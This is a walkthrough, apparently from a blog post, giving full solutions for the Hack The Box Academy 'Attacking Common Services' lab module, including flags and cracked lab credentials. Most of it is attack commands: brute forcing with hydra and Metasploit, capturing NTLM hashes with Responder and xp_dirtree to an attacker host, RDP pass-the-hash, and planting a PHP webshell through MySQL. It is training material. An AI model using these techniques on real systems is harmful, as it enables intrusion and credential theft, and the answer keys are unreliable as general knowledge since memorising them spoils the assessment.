@@ -1,0 +1,1212 @@
+# HTB Labs: Part 10 - Attacking Common Services - Full Solutions
+
+source: https://3bdo-fathi.github.io/posts/htb-academy-part-10-attacking-common-services/
+
+Series navigation (top of a post). Styles live in assets/css/editorial.css 
+
+Welcome to Part 10 of our hands-on walkthrough series covering the Hack The Box (HTB) Academy Certified Penetration Testing Specialist (CPTS) track. This series breaks down offensive tradecraft from initial enumeration to privilege escalation, network pivoting, and Active Directory exploitation, focused on underlying mechanics and practical remediation.
+
+In this installment, we conduct an exhaustive technical deep-dive into Attacking Common Services (Tier II • Medium • Offensive). We break down the underlying mechanics of exploiting common network infrastructure services including SMB, FTP, SSH, RDP, MySQL, MSSQL, Oracle TNS, and DNS, dissect hands-on offensive vectors, analyze realistic defensive telemetry, and walk through the lab exercises step-by-step with practical methodology notes.
+
+## Module Specifications & Target Architecture
+
+| Attribute | Specification |
+
+| Module Name | Attacking Common Services |
+
+| Official HTB Academy Track | https://academy.hackthebox.com/module/116 |
+
+| Curriculum Tier & Difficulty | Tier II • Medium |
+
+| Certification Pathway | HTB Certified Penetration Testing Specialist (CPTS) (Part 10 of 41) |
+
+| Author & Technical Attribution | Abdulrahman M. Fathi (0x3bdo) |
+
+| Content Focus | Hands-on Walkthrough & Remediation |
+
+## Key Technical Takeaways
+
+- SMB Exploitation: Harvests sensitive documents, writes payloads to accessible shares, and executes remote commands via PsExec and Impacket.
+
+- Database Attacks: Interrogates MySQL and MSSQL servers, abuses `xp_cmdshell` for command execution, and extracts password hashes.
+
+- Remote Management Vectors: Bypasses SSH key restrictions, audits RDP security levels, and captures NTLM authentication handshakes.
+
+- Protocol Misconfigurations: Exploits anonymous FTP uploads, DNS zone transfers, and exposed Oracle TNS listener procedures.
+
+- Privilege Escalation Paths: Converts compromised service accounts into full operating system administrative access.
+
+## Executive Summary & Assessment Scope
+
+Enterprise networks rely on a suite of common infrastructure services for file sharing, database storage, and remote administration. When these daemons are improperly configured, vulnerable to credential reuse, or running unpatched software versions, they represent prime targets for initial compromise and lateral movement.
+
+This module deconstructs offensive techniques targeting SMB, FTP, SSH, RDP, MySQL, and MSSQL. We walk through credential attacks, command execution primitives, share manipulation, and database exploitation, validating every exercise with complete flag solutions.
+
+## Hands-on Lab Walkthrough & Methodology
+
+### Attacking Common Services
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+wget <link to zip>
+```
+
+and then extract the zip using the command:
+
+```
+1
+unzip <downloaded zip>
+```
+
+### Attacking FTP
+
+Lab Question (Page 2): What port is the FTP service running on?
+
+Flag / Answer: `2121`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s run nmap on the target machine:
+
+```
+1
+nmap <target-IP>
+```
+
+We can see on port 2121 the ftp proxy service.
+
+Lab Question: What username is available for the FTP server?
+
+Flag / Answer: `robin`
+
+#### Technical Methodology & Exploit Execution:
+
+Let’s initiate more thorough nmap scan on the found port 2121, using
+the command:
+
+```
+1
+nmap -sC -sV -p 2121 <target-IP>
+```
+
+[img: Figure 2.1 — Lab execution and output verification (Page 2)]
+
+#### Technical Methodology & Exploit Execution:
+
+get users.list
+get passwords.list
+
+[img: Figure 3.1 — Lab execution and output verification (Page 3)]
+Figure 3.1 — Lab execution and output verification (Page 3)
+
+[img: Figure 3.2 — Lab execution and output verification (Page 3)]
+Figure 3.2 — Lab execution and output verification (Page 3)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+2
+hydra -L users.list -P passwords.list ftp://<target-IP>:2121
+-t 48
+```
+
+The bruteforce found the credentials ‘robin:7iz4rnckjsduza7’
+
+[img: Figure 4.1 — Lab execution and output verification (Page 4)]
+Figure 4.1 — Lab execution and output verification (Page 4)
+
+[img: Figure 4.2 — Lab execution and output verification (Page 4)]
+Figure 4.2 — Lab execution and output verification (Page 4)
+
+Lab Question (Page 5): Use the discovered username with its password to login via SSH and obtain the flag.txt file. Submit the contents as your answer.
+
+Flag / Answer: `HTB{ATT4CK1NG_F7P_53RV1C3}`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s use the credentials obtained in the previous question to ssh login
+to the target machine:
+
+```
+1
+2
+ssh robin@<target-IP>
+then enter the password:
+```
+
+*
+*
+
+Then we will find the flag in the present working directory:
+
+[img: Figure 5.1 — Lab execution and output verification (Page 5)]
+Figure 5.1 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.2 — Lab execution and output verification (Page 5)]
+Figure 5.2 — Lab execution and output verification (Page 5)
+
+[img: Figure 5.3 — Lab execution and output verification (Page 5)]
+Figure 5.3 — Lab execution and output verification (Page 5)
+
+### Attacking SMB
+
+Lab Question (Page 6): What is the name of the shared folder with READ permissions?
+
+Flag / Answer: `GGJ`
+
+#### Technical Methodology & Exploit Execution:
+
+Method 1: we can use crackmapexec to get a list of shares, anonymously. We
+will use the command:
+
+```
+1
+crackmapexec smb <target-IP> --shares -u '' -p ''
+```
+
+*
+*
+
+There is the share ‘GGJ’ which has read permissions for any user.
+
+Method 2: We can also use smbmap
+`smbmap -H <target-IP>`
+
+[img: Figure 6.1 — Lab execution and output verification (Page 6)]
+Figure 6.1 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.2 — Lab execution and output verification (Page 6)]
+Figure 6.2 — Lab execution and output verification (Page 6)
+
+[img: Figure 6.3 — Lab execution and output verification (Page 6)]
+Figure 6.3 — Lab execution and output verification (Page 6)
+
+### Metasploit
+
+Lab Question (Page 7): What is the password for the username “jason”?
+
+Flag / Answer: `34c8zuNBo91!@28Bszh`
+
+#### Technical Methodology & Exploit Execution:
+
+we will use the default password list to brute force ‘jason’ username
+on the SMB service.
+We will download the password list and extract the downloaded zip to a output
+file called ‘pws.list.
+Then we will bruteforce the SMB service, on ‘jason’ username using
+Metasploit:
+
+```
+1
+msfconsole
+```
+
+to open Metasploit console, and in it we run the following settings:
+
+```
+1
+2
+3
+4
+5
+6
+use auxiliary/scanner/smb/smb_login
+set SMBUser jason
+set pass_file pws.list
+set rhosts <target-IP>
+set VERBOSE false
+set STOP_ON_SUCCESS true
+```
+
+and when all is set:
+
+```
+1
+run
+```
+
+[img: Figure 7.1 — Lab execution and output verification (Page 7)]
+Figure 7.1 — Lab execution and output verification (Page 7)
+
+Lab Question (Page 8): Login as the user “jason” via SSH and find the flag.txt file. Submit the contents as your answer.
+
+Flag / Answer: `HTB{SMB_4TT4CKS_2349872359}`
+
+#### Technical Methodology & Exploit Execution:
+
+attempting to ssh with Jason username and password will result in
+failure:
+
+The ssh requires a private key.
+Now, during the previous question I first attempted to obtain the password via
+the SMB GGJ share, with anonymous login, and there was there ‘id_rsa’ but
+there was no download permissions.
+Let’s try to access the share again, this time with ‘jason’ credentials – we can use ‘smbclient’ to download the file using 1 command:
+
+```
+1
+2
+smbclient //10.129.130.196/GGJ -U jason -c 'get id_rsa
+id_rsa'
+```
+
+and we enter the obtained password:
+
+Let’s give the ‘id_rsa’ chmod 600 (only file’s owner can read it), and then
+reattempt to ssh login:
+
+```
+1
+2
+chmod 600 id_rsa
+ssh -i id_rsa jason@<target-IP>
+```
+
+[img: Figure 8.1 — Lab execution and output verification (Page 8)]
+Figure 8.1 — Lab execution and output verification (Page 8)
+
+[img: Figure 8.2 — Lab execution and output verification (Page 8)]
+Figure 8.2 — Lab execution and output verification (Page 8)
+
+we are in.
+let’s obtain the flag:
+
+[img: Figure 9.1 — Lab execution and output verification (Page 9)]
+Figure 9.1 — Lab execution and output verification (Page 9)
+
+[img: Figure 9.2 — Lab execution and output verification (Page 9)]
+Figure 9.2 — Lab execution and output verification (Page 9)
+
+### Attacking SQL Databases
+
+Lab Question (Page 10): What is the password for the “mssqlsvc” user?
+
+Flag / Answer: `princess1`
+
+#### Technical Methodology & Exploit Execution:
+
+we will begin with nmap scan to see with what we are dealing with:
+
+```
+1
+nmap -sV <target-IP>
+```
+
+It is a windows machine, running mssql on port 1433.
+Let’s login to the mssql service with the provided credentials from the section
+‘htbdbuser:MSSQLAccess01!’:
+
+```
+1
+mssqlclient.py -p 1433 htbdbuser@10.129.203.12
+```
+
+then enter the password:
+
+[img: Figure 10.1 — Lab execution and output verification (Page 10)]
+Figure 10.1 — Lab execution and output verification (Page 10)
+
+[img: Figure 10.2 — Lab execution and output verification (Page 10)]
+Figure 10.2 — Lab execution and output verification (Page 10)
+
+We are in. let’s see what non-default databases we are dealing with here:
+SELECT name FROM sys.databases WHERE name NOT IN (‘master’,
+‘tempdb’, ‘model’, ‘msdb’, ‘resource’);
+
+There are 2 databases – ‘hmaildb’ and ‘flagDB’, attempting to open either of
+them will result with ‘access denied’:
+
+So in order to open them, we need to find ‘mssqlsvc’ credentials.
+Attempting to enable ‘xp_cmdshell’ won’t work – our default user does not
+have the access to do so. So we will have to do something else.
+
+On the pwnbox – let’s start ‘responder’ on the interface linked to the target
+machine – ‘tun0’:
+
+```
+1
+sudo responder -I tun0
+```
+
+[img: Figure 11.1 — Lab execution and output verification (Page 11)]
+Figure 11.1 — Lab execution and output verification (Page 11)
+
+[img: Figure 11.2 — Lab execution and output verification (Page 11)]
+Figure 11.2 — Lab execution and output verification (Page 11)
+
+#### Technical Methodology & Exploit Execution:
+
+```
+1
+xp_dirtree '\\<attacker-IP>\share\'
+```
+
+and while on the mssql CLI we wont get anything seems to be meaningful:
+
+On the responder – we will capture the NTLMv2 hash of ‘mssqlsvc’:
+
+[img: Figure 12.1 — Lab execution and output verification (Page 12)]
+Figure 12.1 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.2 — Lab execution and output verification (Page 12)]
+Figure 12.2 — Lab execution and output verification (Page 12)
+
+[img: Figure 12.3 — Lab execution and output verification (Page 12)]
+Figure 12.3 — Lab execution and output verification (Page 12)
+
+We obtained NTLMv2 hash, we will put that in a file called ‘hash.txt’:
+
+```
+1
+echo 'mssqlsvc::WIN-02-4c....00' > hash.txt
+```
+
+We need to crack it.
+Let’s get to the pwnbox the rockyou.txt wordlist, and run the bruteforce on the
+hash using hashcat:
+
+```
+1
+hashcat -m 5600 hash.txt rockyou.txt
+```
+
+where -m 5600 is for NTLMv2 hash:
+
+*
+*
+
+[img: Figure 13.1 — Lab execution and output verification (Page 13)]
+Figure 13.1 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.2 — Lab execution and output verification (Page 13)]
+Figure 13.2 — Lab execution and output verification (Page 13)
+
+[img: Figure 13.3 — Lab execution and output verification (Page 13)]
+Figure 13.3 — Lab execution and output verification (Page 13)
+
+Lab Question (Page 14): Enumerate the “flagDB” database and submit a flag as your answer.
+
+Flag / Answer: `HTB{!_l0v3_#4$#!n9_4nd_r3$p0nd3r}`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s attempt to login to the MSSQL service to ‘mssqlsvc’ user in the
+same way we did with ‘htbdbuser’:
+
+```
+1
+mssqlclient.py -p 1433 mssqlsvc@<target-IP> we enter the obtained 'princess1' password..
+```
+
+We get ‘Encryption required’, and failed login.
+
+To solve it, we will add the ‘-windows-auth’ flag to the login command:
+
+```
+1
+mssqlclient.py -p 1433 mssqlsvc@<target-IP> -windows-auth
+```
+
+We are in.
+
+Let’s use the ‘flagDB’ database we failed to access in the previous question:
+
+```
+1
+USE flagDB;
+```
+
+[img: Figure 14.1 — Lab execution and output verification (Page 14)]
+Figure 14.1 — Lab execution and output verification (Page 14)
+
+[img: Figure 14.2 — Lab execution and output verification (Page 14)]
+Figure 14.2 — Lab execution and output verification (Page 14)
+
+Access granted.
+Let’s see what tables we have on that database:
+SELECT TABLE_NAME FROM INFORMATION_SCHEMA.TABLES WHERE
+TABLE_TYPE = ‘BASE TABLE’ AND TABLE_CATALOG = ‘flagDB’;
+
+The table is ‘tb_flag’.
+Let’s get the content of that table:
+select * from tb_flag;
+
+[img: Figure 15.1 — Lab execution and output verification (Page 15)]
+Figure 15.1 — Lab execution and output verification (Page 15)
+
+[img: Figure 15.2 — Lab execution and output verification (Page 15)]
+Figure 15.2 — Lab execution and output verification (Page 15)
+
+[img: Figure 15.3 — Lab execution and output verification (Page 15)]
+Figure 15.3 — Lab execution and output verification (Page 15)
+
+### Attacking RDP
+
+Lab Question (Page 16): What is the name of the file that was left on the Desktop? (Format example: filename.txt)
+
+Flag / Answer: `pentest-notes.txt`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s RDP login to the target machine with the provided credentials
+‘htb-rdp:HTBRocks!’ using the command:
+
+```
+1
+xfreerdp /v:<Target IP> /u:htb-rdp /p:HTBRocks! /dynamic-resolution
+```
+
+We immidiaetly can observe the file on the desktop – ‘pentest-notes.txt’
+
+Lab Question: Which registry key needs to be changed to allow Pass-the-Hash with the RDP protocol?
+
+Flag / Answer: `DisableRestrictedAdmin`
+
+#### Technical Methodology & Exploit Execution:
+
+‘restricted Admin Mode, which is disabled by default, should be enabled on the
+target host; otherwise, we will be prompted with the following error:
+This can be enabled by adding a new registry key DisableRestrictedAdmin (REG_DWORD)
+under HKEY_LOCAL_MACHINE\System\CurrentControlSet\Control\Lsa.’
+
+[img: Figure 16.1 — Lab execution and output verification (Page 16)]
+Figure 16.1 — Lab execution and output verification (Page 16)
+
+Lab Question (Page 17): Connect via RDP with the Administrator account and submit the flag.txt as you answer.
+
+Flag / Answer: `HTB{RDP_P4$$_Th3_H4$#}`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s open the ‘pentest-notes.txt’ we found:
+
+The full message in the file is this:
+‘We found a hash from another machine Administrator account, we tried the
+hash in this computer but it didn’t work, it doesn’t have SMB or WinRM open,
+RDP Pass the Hash is not working.
+
+User: Administrator
+Hash: 0E14B9D6330BF16C30B1924111104824’
+
+Well then – let’s enable RDP pass the hash, and RDP login with the
+administrator hash.
+To enable RDP we will change the ‘DisableRestrictedAdmin’ registry key, we will use the cmd command:
+
+```
+1
+reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
+```
+
+Now we exit the ‘htb-rdp’ RDP session, and RDP login with the administrator
+hash, using the xfreerdp command:
+
+```
+1
+xfreerdp /v:<target-IP> /u:Administrator /pth:0E14B9D6330BF16C30B1924111104824 /dynamic-resolution
+```
+
+[img: Figure 17.1 — Lab execution and output verification (Page 17)]
+Figure 17.1 — Lab execution and output verification (Page 17)
+
+[img: Figure 17.2 — Lab execution and output verification (Page 17)]
+Figure 17.2 — Lab execution and output verification (Page 17)
+
+Here is the flag:
+
+[img: Figure 18.1 — Lab execution and output verification (Page 18)]
+Figure 18.1 — Lab execution and output verification (Page 18)
+
+[img: Figure 18.2 — Lab execution and output verification (Page 18)]
+Figure 18.2 — Lab execution and output verification (Page 18)
+
+### Attacking DNS
+
+Lab Question (Page 19): Find all available DNS records for the “inlanefreight.htb” domain on the target name server and submit the flag found as a DNS record as the answer.
+
+Flag / Answer: `HTB{LUIHNFAS2871SJK1259991}`
+
+#### Technical Methodology & Exploit Execution:
+
+First, we will have to run subdomain brute-force enumeration.
+We will use the tool ‘subbrute’
+Let’s clone it and ready it for execution:
+
+```
+1
+git clone https://github.com/TheRook/subbrute.git >> /dev/null 2>&1
+```
+
+```
+1
+cd subbrute
+```
+
+Before we proceed, we need find the nameserver of the domain, we will use
+the command:
+
+```
+1
+2
+dig ns inlanefreight.htb @<target-IP>
+a single answer – 'ns.inlanefreight.htb'. that's our nameserver:
+```
+
+[img: Figure 19.1 — Lab execution and output verification (Page 19)]
+Figure 19.1 — Lab execution and output verification (Page 19)
+
+[img: Figure 19.2 — Lab execution and output verification (Page 19)]
+Figure 19.2 — Lab execution and output verification (Page 19)
+
+Now, we need to link the nameserver to the target IP in ‘/etc/hosts’:
+
+```
+1
+sudo nano /etc/hosts
+```
+
+and in it:
+`<target-IP>` ns1.inlanefreight.htb
+
+Back to ‘subbrute’ folder:
+Let’s put the nameserver in the ‘resolvers.txt’.
+
+```
+1
+echo "ns.inlanefreight.htb" > resolvers.txt
+```
+
+```
+1
+./subbrute.py inlanefreight.htb -s names.txt -r
+```
+
+resolvers.txt
+
+It found some results before it collapsed with an error, after some trial and
+error – Let’s check the ‘hr.inlanefreight.htb’ subdomain, and run zone transfer
+on it:
+
+[img: Figure 20.1 — Lab execution and output verification (Page 20)]
+Figure 20.1 — Lab execution and output verification (Page 20)
+
+[img: Figure 20.2 — Lab execution and output verification (Page 20)]
+Figure 20.2 — Lab execution and output verification (Page 20)
+
+```
+1
+dig axfr @<target-IP> hr.inlanefreight.htb
+```
+
+[img: Figure 21.1 — Lab execution and output verification (Page 21)]
+Figure 21.1 — Lab execution and output verification (Page 21)
+
+### Attacking Email Services
+
+Lab Question (Page 22): What is the available username for the domain inlanefreight.htb in the SMTP server?
+
+Flag / Answer: `marlin`
+
+#### Technical Methodology & Exploit Execution:
+
+we will get the ‘users.list’ from the resources bag to the pwnbox, and run smtp bruteforce using the command:
+
+```
+1
+2
+smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
+`<target-IP>`
+```
+
+[img: Figure 22.1 — Lab execution and output verification (Page 22)]
+Figure 22.1 — Lab execution and output verification (Page 22)
+
+Lab Question (Page 23): Access the email account using the user credentials that you discovered and submit the flag in the email as your answer.
+
+Flag / Answer: `HTB{w34k_p4$$w0rd}`
+
+#### Technical Methodology & Exploit Execution:
+
+from the last screenshot in the previous question – we will take the
+username combined with the domain (which together comprised the mail),
+and run pop3 brute force, using hydra on the resources bag ‘pws.list’:
+
+```
+1
+2
+hydra -l marlin@inlanefreight.htb -P pws.list -f
+pop3://<target-IP>
+```
+
+The credentials are ‘marlin@inlanefreight.htb:poohbear’.
+Now, time to login to the pop3 email service and get the flag:
+`telnet <target-IP> 110`
+
+Pop3 CLI is opened, let’s login:
+USER marlin@inlanefreight.htb
+PASS poohbear
+
+[img: Figure 23.1 — Lab execution and output verification (Page 23)]
+Figure 23.1 — Lab execution and output verification (Page 23)
+
+[img: Figure 23.2 — Lab execution and output verification (Page 23)]
+Figure 23.2 — Lab execution and output verification (Page 23)
+
+Mailbox is locked and ready, we are in. let’s list the mails:
+LIST
+
+1 message, let’s open it:
+RETR 1
+
+*
+*
+
+[img: Figure 24.1 — Lab execution and output verification (Page 24)]
+Figure 24.1 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.2 — Lab execution and output verification (Page 24)]
+Figure 24.2 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.3 — Lab execution and output verification (Page 24)]
+Figure 24.3 — Lab execution and output verification (Page 24)
+
+[img: Figure 24.4 — Lab execution and output verification (Page 24)]
+Figure 24.4 — Lab execution and output verification (Page 24)
+
+### Capstone: Skills Assessment
+
+Lab Question (Page 25): You are targeting the inlanefreight.htb domain. Assess the target server and obtain the contents of the flag.txt file. Submit it as the answer.
+
+Flag / Answer: `HTB{t#3r3_4r3_tw0_w4y$_t0_93t_t#3_fl49}`
+
+#### Technical Methodology & Exploit Execution:
+
+*note – as it took me several sessions to solve this, the target IP
+addresses may change throughout the screenshots. *
+we will begin with nmap the target machine to see what services are running
+our there:
+
+The machine is running smtp, let’s use that to run username emumaration. We
+will download from the resources bag the ‘users.list’ file, and run the following
+enumeration command:
+smtp-user-enum -M RCPT -U users.list -D inlanefreight.htb -t
+`<target-IP>`
+
+[img: Figure 25.1 — Lab execution and output verification (Page 25)]
+Figure 25.1 — Lab execution and output verification (Page 25)
+
+[img: Figure 25.2 — Lab execution and output verification (Page 25)]
+Figure 25.2 — Lab execution and output verification (Page 25)
+
+We found the username ‘fiona’,or more precisely – ‘fiona@inlanefreight.htb’ as
+valid username. Let’s get her password, we will bruteforce the smtp service
+with hydra, using rockyou.txt wordlist:
+
+```
+1
+2
+hydra -l fiona@inlanefreight.htb -P rockyou.txt -f
+`smtp://<target-IP>`
+```
+
+The credentials are: ‘fiona:987654321’.
+Now that we know the credentials, let’s open the https website, which we saw
+running on the nmap scan:
+`https://<target-IP>`
+
+And we will be required to enter credentials:
+
+[img: Figure 26.1 — Lab execution and output verification (Page 26)]
+Figure 26.1 — Lab execution and output verification (Page 26)
+
+[img: Figure 26.2 — Lab execution and output verification (Page 26)]
+Figure 26.2 — Lab execution and output verification (Page 26)
+
+We will enter the obtained fiona credentials: ‘fiona:987654321’, and go in
+
+It seems to got to some file server, with 2 files available for download. Let’s
+download them and open them in the pwnbox:
+
+What we can see, that there are 2 servers running on the machine, the first one
+– CoreFTP service is running on port 21 and 443, is the FTP server. Where we
+just accesses via the https, and can upload and download files, which are
+stored in the path of ‘C:\CoreFTP’. And Apache service, running on http port 80
+(and 4443) – which its files are stored in ‘C:\xampp\htdocs’.
+Let’s take a look in the http website:
+`http://<target-IP>`
+
+[img: Figure 27.1 — Lab execution and output verification (Page 27)]
+Figure 27.1 — Lab execution and output verification (Page 27)
+
+[img: Figure 27.2 — Lab execution and output verification (Page 27)]
+Figure 27.2 — Lab execution and output verification (Page 27)
+
+[img: Figure 27.3 — Lab execution and output verification (Page 27)]
+Figure 27.3 — Lab execution and output verification (Page 27)
+
+#### Technical Methodology & Exploit Execution:
+
+`mysql -h <target-IP> -P 3306 -u fiona -p`
+
+We are in.
+To upload the webshell - We will use the command:
+SELECT “<?php system($_GET[‘cmd’]); ?>” into outfile
+“C:\xampp\htdocs\backdoor.php”;
+Naming it ‘backdoor.php’
+
+[img: Figure 28.1 — Lab execution and output verification (Page 28)]
+Figure 28.1 — Lab execution and output verification (Page 28)
+
+[img: Figure 28.2 — Lab execution and output verification (Page 28)]
+Figure 28.2 — Lab execution and output verification (Page 28)
+
+The file is uploaded.
+Let’s have a small test of running ‘whoami’:
+`http://<target-IP>/backdoor.php?cmd=whoami`
+
+We are system.
+Now let’s run ‘dir’:
+`http://<target-IP>/backdoor.php?cmd=dir`
+
+We can see the ‘backdoor.php’here along with other files. We are also can see
+the present working directory (in the first output line).
+After some trial and error about flag can be found in the Admininistrator’s
+Desktop:
+`http://<target-IP>/backdoor.php?cmd=dir`
+C:\Users\Administrator\Desktop
+
+[img: Figure 29.1 — Lab execution and output verification (Page 29)]
+Figure 29.1 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.2 — Lab execution and output verification (Page 29)]
+Figure 29.2 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.3 — Lab execution and output verification (Page 29)]
+Figure 29.3 — Lab execution and output verification (Page 29)
+
+[img: Figure 29.4 — Lab execution and output verification (Page 29)]
+Figure 29.4 — Lab execution and output verification (Page 29)
+
+#### Technical Methodology & Exploit Execution:
+
+`http://<target-IP>/backdoor.php?cmd=type%20C:\Users\Administrator\Desktop\f`
+lag.txt
+
+We can also get the file from the mysql CLI, using ‘LOAD_FILE’ function (in
+theory it doesn’t required the webshell, but the webshell was used to locate
+the flag’s path):
+select
+LOAD_FILE(‘C:\Users\Administrator\Desktop\flag.txt’);
+or
+select LOAD_FILE(‘C:/Users/Administrator/Desktop/flag.txt’);
+
+[img: Figure 30.1 — Lab execution and output verification (Page 30)]
+Figure 30.1 — Lab execution and output verification (Page 30)
+
+[img: Figure 30.2 — Lab execution and output verification (Page 30)]
+Figure 30.2 — Lab execution and output verification (Page 30)
+
+### Attacking Common Services - Medium
+
+Lab Question (Page 31): Assess the target server and find the flag.txt file. Submit the contents of this file as your answer.
+
+Flag / Answer: `HTB{1qay2wsx3EDC4rfv_M3D1UM}`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s start with nmap scan to determine what services are running on
+the server, we will make sure to scan ALL ports:
+
+```
+1
+nmap <target-IP> -p-
+```
+
+we can see it is a ubuntu machine, running ssh, dns, pop3 and ftp proxy.
+
+Port 30021 looks interesting:
+
+```
+1
+nmap <target-IP> -p 30021 -sV
+```
+
+It seems we are dealing with ftp port.
+
+[img: Figure 31.1 — Lab execution and output verification (Page 31)]
+Figure 31.1 — Lab execution and output verification (Page 31)
+
+[img: Figure 31.2 — Lab execution and output verification (Page 31)]
+Figure 31.2 — Lab execution and output verification (Page 31)
+
+Let’s conduct further scans on it:
+
+```
+1
+nmap <target-IP> -p 30021 -sV -sC
+```
+
+anonymous FTP login is enabled.
+
+Let’s see what’s inside:
+`ftp <target-IP> 30021`
+and ‘ls’ the server:
+
+There is a directory called ‘simon’.
+
+[img: Figure 32.1 — Lab execution and output verification (Page 32)]
+Figure 32.1 — Lab execution and output verification (Page 32)
+
+[img: Figure 32.2 — Lab execution and output verification (Page 32)]
+Figure 32.2 — Lab execution and output verification (Page 32)
+
+Let’s enter it, see what’s inside and get it:
+
+We’ve downloaded from the ftp server ‘mynotes.txt’.
+Let’s open the ‘mynotes.txt’ file see what’s inside:
+
+We can use ‘simon’ username and the mynotes.txt as password list to attempt
+to bruteforce the ssh service, also found on the nmap scan
+
+```
+1
+hydra -l simon -P mynotes.txt ssh://<target-IP>
+```
+
+We found a password – the credentials are ‘simon:8Ns8j1b!23hs4921smHzwn’
+
+[img: Figure 33.1 — Lab execution and output verification (Page 33)]
+Figure 33.1 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.2 — Lab execution and output verification (Page 33)]
+Figure 33.2 — Lab execution and output verification (Page 33)
+
+[img: Figure 33.3 — Lab execution and output verification (Page 33)]
+Figure 33.3 — Lab execution and output verification (Page 33)
+
+Let’s ssh login to the target machine using the obtained credentials:
+
+```
+1
+2
+ssh simon@<target-IP>
+then enter the password:
+```
+
+We are in. let’s see what’s is in the home’s directory, and take the flag in it:
+
+[img: Figure 34.1 — Lab execution and output verification (Page 34)]
+Figure 34.1 — Lab execution and output verification (Page 34)
+
+[img: Figure 34.2 — Lab execution and output verification (Page 34)]
+Figure 34.2 — Lab execution and output verification (Page 34)
+
+### Attacking Common Services - Hard
+
+Lab Question (Page 35): What file can you retrieve that belongs to the user “simon”? (Format: filename.txt)
+
+Flag / Answer: `random.txt`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s start by nmap scan the server:
+
+```
+1
+nmap <target-IP>
+```
+
+We have smb service running, on the windows machine.
+
+As we are told in the question to look for the user simon – let’s use Metasploit
+to bruteforce the user simon, along with the resources bag password list:
+
+```
+1
+msfconsole
+```
+
+to open Metasploit console, and in it we run the following settings:
+
+```
+1
+2
+3
+4
+5
+6
+use auxiliary/scanner/smb/smb_login
+set SMBUser simon
+set pass_file pws.list
+set rhosts <target-IP>
+set VERBOSE false
+set STOP_ON_SUCCESS true
+```
+
+[img: Figure 35.1 — Lab execution and output verification (Page 35)]
+Figure 35.1 — Lab execution and output verification (Page 35)
+
+Credentials found: ‘simon:liverpool’
+
+Let’s see what shares simon can access:
+
+```
+1
+crackmapexec smb <target-IP> -u simon -p liverpool --shares
+```
+
+*
+*
+
+Simon has read permissions to the share ‘Home’.
+
+Now, connecting normally to that share:
+
+```
+1
+smbclient -U simon \\\\<target-IP>\\home
+```
+
+[img: Figure 36.1 — Lab execution and output verification (Page 36)]
+Figure 36.1 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.2 — Lab execution and output verification (Page 36)]
+Figure 36.2 — Lab execution and output verification (Page 36)
+
+[img: Figure 36.3 — Lab execution and output verification (Page 36)]
+Figure 36.3 — Lab execution and output verification (Page 36)
+
+There are numerous directories to search, it might be tedious with the smb CLI.
+
+So instead we will mount the share to the pwnbox, for more convenient
+interface:
+
+```
+1
+mkdir imported_data
+```
+
+```
+1
+2
+sudo mount -t cifs //<target-IP>/"home" imported_data -o
+username=simon,password=liverpool
+```
+
+The share’s was successfully mounted to ‘imported_data’ directory.
+
+Let’s look for all txt files within the directory:
+
+```
+1
+find imported_data/ -type f -name *.txt 2>/dev/null
+```
+
+We can easily observe that Simon txt file is ‘random.txt’.
+
+[img: Figure 37.1 — Lab execution and output verification (Page 37)]
+Figure 37.1 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.2 — Lab execution and output verification (Page 37)]
+Figure 37.2 — Lab execution and output verification (Page 37)
+
+[img: Figure 37.3 — Lab execution and output verification (Page 37)]
+Figure 37.3 — Lab execution and output verification (Page 37)
+
+Lab Question (Page 38): Enumerate the target and find a password for the user Fiona. What is her password?
+
+Flag / Answer: `48Ns72!bns74@S84NNNSl`
+
+#### Technical Methodology & Exploit Execution:
+
+in the last screenshot in the previous question we can also see
+‘creds.txt’ belonging to Fiona.
+Let’s check its content:
+
+```
+1
+cat imported_data/IT/Fiona/creds.txt
+```
+
+There are several options. As we see the title ‘Windows Creds’, we will
+bruteforce the RDP service appeared in the nmap results (port 3389), using the
+obtained creds file as password wordlist:
+
+```
+1
+2
+hydra -l fiona -P imported_data/IT/Fiona/creds.txt
+`rdp://<target-IP>`
+```
+
+The credentials are ‘fiona:48Ns72!bns74@S84NNNSl’
+
+[img: Figure 38.1 — Lab execution and output verification (Page 38)]
+Figure 38.1 — Lab execution and output verification (Page 38)
+
+[img: Figure 38.2 — Lab execution and output verification (Page 38)]
+Figure 38.2 — Lab execution and output verification (Page 38)
+
+Lab Question (Page 39): Once logged in, what other user can we compromise to gain admin privileges?
+
+Flag / Answer: `john`
+
+#### Technical Methodology & Exploit Execution:
+
+let’s MSSQL login to fiona’s user with the obtained credentials:
+`mssqlclient.py -p 1433 fiona@<target-IP> -windows-auth`
+
+We are in. in the mssql CLI, we run the the impersonate check command on
+MSSQL, which gives us the list of users Fiona can impersonate:
+SELECT distinct b.name FROM sys.server_permissions a INNER
+JOIN sys.server_principals b ON a.grantor_principal_id =
+b.principal_id WHERE a.permission_name = ‘IMPERSONATE’;
+
+In addition to simon – we can also impersonate john.
+
+[img: Figure 39.1 — Lab execution and output verification (Page 39)]
+Figure 39.1 — Lab execution and output verification (Page 39)
+
+[img: Figure 39.2 — Lab execution and output verification (Page 39)]
+Figure 39.2 — Lab execution and output verification (Page 39)
+
+Lab Question (Page 40): Submit the contents of the flag.txt file on the Administrator Desktop.
+
+Flag / Answer: `HTB{46u$!n9_l!nk3d_$3rv3r$}`
+
+#### Technical Methodology & Exploit Execution:
+
+in the previous question we established we can impersonate john.
